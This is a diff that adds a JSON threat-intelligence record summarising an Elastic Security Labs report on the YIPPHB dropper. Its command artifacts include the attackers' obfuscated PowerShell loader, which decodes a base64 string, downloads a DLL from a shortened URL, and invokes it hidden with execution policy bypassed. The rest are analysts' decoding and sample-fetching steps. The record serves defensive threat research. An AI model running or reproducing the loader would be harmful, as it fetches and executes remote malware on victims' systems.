@@ -1,0 +1,78 @@
+{
+ "id": "2022-11-21-elastic-labs-doing-time-with-the-yipphb-dropper",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Doing time with the YIPPHB dropper",
+ "url": "https://www.elastic.co/security-labs/threat-command/doing-time-with-the-yipphb-dropper",
+ "published": "2022-11-21",
+ "summary": "Elastic Security Labs outlines the steps collect and analyze the various stages of the REF4526 intrusion set. This intrusion set uses a creative approach of Unicode icons in Powershell scripts to install a loader, a dropper, and RAT implants.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -command $iUqm = 'JABSAG8AZABhAEMAbwBwAHkAIAA9ACAAJwATIK8ArwATIBMgrwATIBMgrwCvACcAOwBbAEIAeQB0AG⌚⌚⌚AWwBdAF0AIAAkAEQATABMACAAPQAgAFsAcwB5AHMAdABlAG0ALgBDAG8AbgB2AG⌚⌚⌚AcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQA⌚⌚⌚wB0AHIAaQBuAGcAKAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAG⌚⌚⌚AdAAuAFcAZQBiAEMAbABpAG⌚⌚⌚AbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQA⌚⌚⌚wB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwB0AGkAbgB5AH⌚⌚⌚AcgBsAC4AYwBvAG0ALwAyAG⌚⌚⌚AcgBwAGgANgBjAHMAJwApACkAOwBbAHMAeQBzAHQAZQBtAC4AQQBwAHAARABvAG0AYQBpAG4AXQA6ADoAQwB1AHIAcgBlAG4AdABEAG8AbQBhAGkAbgAuAEwAbwBhAGQAKAAkAEQATABMACkALgBHAG⌚⌚⌚AdAB⌚⌚⌚AHkAcABlACgAJwBOAHcAZwBvAHgATQAuAEsA⌚⌚⌚ABKAGEATgBqACcAKQAuAEcAZQB0AE0AZQB0AGgAbwBkACgAJwBQAF⌚⌚⌚AbABHAEsAQQAnACkALgBJAG4AdgBvAGsAZQAoACQAbgB1AGwAbAAsACAAWwBvAGIAagBlAGMAdABbAF0AXQAgACgAJwB0AHgAdAAuADAAMAAwADgAdABjAG8AMAAxAC8AMQA3ADkAOAAxADIAOAAyADQAOQAzADgAMgA4ADgANAAzADAAMQAvADMAMgA1ADkANwAxADkAMgA0ADkAOQA2ADMANgA1ADYANQA5AC8AcwB0AG4AZQBtAGgAYwBhAHQAdABhAC8AbQBvAGMALgBwAHAAYQBkAHIAbwBjAHMAaQBkAC4AbgBkAGMALwAvADoAcwBwAHQAdABoACcAIAAsACAAJABSAG8AZABhAEMAbwBwAHkAIAAsACAAJwAQEMwGJwbMBicAIAApACkA';$OWjuxD = [system.Text.Encoding]::Unicode.GetString( [system.Convert]::FromBase64String( $iUqm.replace('⌚⌚⌚','U') ) );$OWjuxD = $OWjuxD.replace('-¯¯--¯--¯¯', '[redacted].vbs');powershell.exe -windowstyle hidden -ExecutionPolicy Bypss -NoProfile -Command $OWjuxD",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Loader phase"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl https://unshorten.me/json/tinyurl.com/2erph6cs",
+   "program": "curl",
+   "section": "Loader phase"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cat dllsica.txt | base64 -D | xxd | head",
+   "program": "cat",
+   "section": "Loader phase"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cat dllsica.txt | base64 -D > dllsica.bin",
+   "program": "cat",
+   "section": "Loader phase"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"bdw6ufv4/moc.lruynit//:sptth\" | rev",
+   "program": "echo",
+   "section": "Dropper phase"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cat 10oct8000.txt | rev | base64 -D > 10oct8000.bin",
+   "program": "cat",
+   "section": "RAT phase"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "grep -oP ''\\''\\K[A-Za-z0-9+/]+={0,2}(?='\\'';)'",
+   "program": "grep",
+   "section": "Loader and Dropper"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"${line}\" | base64 -d | iconv -f UTF-16 -t UTF-8 | awk '{ if ( match($0, /'\\''([^'\\'']+\\/\\/:s?ptth)'\\''/, arr)) { n=split(arr[1],arr2,\"\"); for(i=1;i<=n;i++){s=arr2[i] s}; print s}; if ( match($0, /'\\''(https?:\\/\\/[^'\\'']+)'\\''/, arr)){ print arr[1] } }'",
+   "program": "echo",
+   "section": "Loader and Dropper"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -v -A \"${USER_AGENT}\" -o \"file-${ctr}\" -L --connect-timeout 10 \"${line}\" 2>>\"log-${ctr}.txt\"",
+   "program": "curl",
+   "section": "RAT"
+  }
+ ]
+}
